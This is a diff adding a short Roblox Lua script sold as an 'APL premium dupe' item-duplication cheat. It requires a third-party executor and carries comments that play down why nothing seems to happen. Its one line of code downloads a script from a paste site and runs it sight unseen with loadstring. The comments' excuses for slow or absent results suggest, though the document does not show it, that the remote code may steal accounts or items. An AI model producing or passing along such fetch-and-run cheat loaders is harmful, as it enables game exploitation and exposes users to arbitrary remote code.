@@ -1,0 +1,22 @@
+--[[
+APL PREMIUM DUPE
+
+REQUIREMENTS:
+
+- Delta or another supported Roblox executor.
+- Delta is recommended for the best experience.
+- Public servers with higher ping are recommended.
+
+IMPORTANT:
+
+- This is not an instant or fast dupe it takes time.
+- Expected rate: approximately 1-2 item every 30–70 seconds.
+- Duplication happens gradually, not immediately.
+- Processing time may vary depending on server conditions and network latency.
+- If nothing happens immediately, it does not necessarily mean the process has failed.
+- Please allow sufficient time for processing.
+
+Results and performance may vary depending on executor compatibility and server conditions.
+]]
+
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/XPxzMiPX75/0"))()
